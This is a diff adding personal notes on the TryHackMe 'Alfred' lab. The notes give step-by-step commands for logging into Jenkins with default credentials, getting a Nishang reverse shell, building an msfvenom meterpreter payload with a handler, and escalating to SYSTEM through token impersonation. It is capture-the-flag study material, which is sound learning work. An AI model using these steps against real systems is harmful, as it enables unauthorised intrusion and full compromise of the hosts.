@@ -1,0 +1,52 @@
+On machine Alfred - TryHackMe
+
+## Gaining Access
+- nmap -Pn
+- machine has ports 80, 3389, 8080 open
+- goto all 3 port site
+- on jenkins page of 8080 default try default creds 
+- admin:admin gives successful login
+- goto build history > project > configure 
+- there is a terminal and we can run commands there
+- copy the command from the walkthrough and paste it there
+- the command contains a ps script search for it on google you will get a repo of nishang
+- copy the script and make a file with same name in our kali machine and paste it there
+- change the ip address and port number in the command on jenkins terminal
+- nc -nvlp 443
+- also python -m SimpleHTTPServer 80
+- click build now on the jenkins
+- shell recieved
+- whoami
+- systeminfo
+
+## Exploitation
+- whoami /priv
+- see that impersonateprivilege is enabled
+- msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=ip LPORT =7777 -f exe > shellex.exe
+- msfconsole
+- use multi/handler
+- set payload windows/x64/meterpreter/reverse_tcp
+- set LHOST
+- set LPORT 7777
+- options
+- run
+- powershell command to run ddirectly
+- Start-Process "shell.exe"
+- shell recieved
+- load incognito
+- getprivs
+- list_tokens -u
+- copy authority system
+- impersonate_token "authority system"
+- shell recieved
+- getuid
+- shell
+- failed
+- migrate to another service
+- migrate 3032
+- failed
+- rerun
+- migrate 1736
+- successful
+- shell
+- whoami
